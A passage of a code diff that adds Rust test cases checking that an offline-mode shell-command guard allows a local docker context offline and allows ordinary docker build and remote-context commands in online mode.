+            .unwrap_or_else(|e| {
+                panic!(
+                    "local-socket `currentContext` must be allowed offline (`{ok_cfg_cmd}`): {e:#}"
+                )
+            });
+        }
+
+        // Verify normal online mode (`offline_mode == false`) permits standard builds and remote contexts.
+        {
+            let _online = ScopedProcessOfflineMode::enter(false);
+            for online_cmd in [
+                "docker build -t app:latest .",
+                "docker --context remote-prod ps",
+            ] {
+                enforce_offline_shell_command(
+                    online_cmd,
+                    &HashMap::new(),
+                    Some(&ws_canon),
+                    "shell_exec",
+                )
+                .unwrap_or_else(|e| {
+                    panic!("online mode must allow `{online_cmd}` without false positives: {e:#}")
+                });
+            }
         }
     }
 }
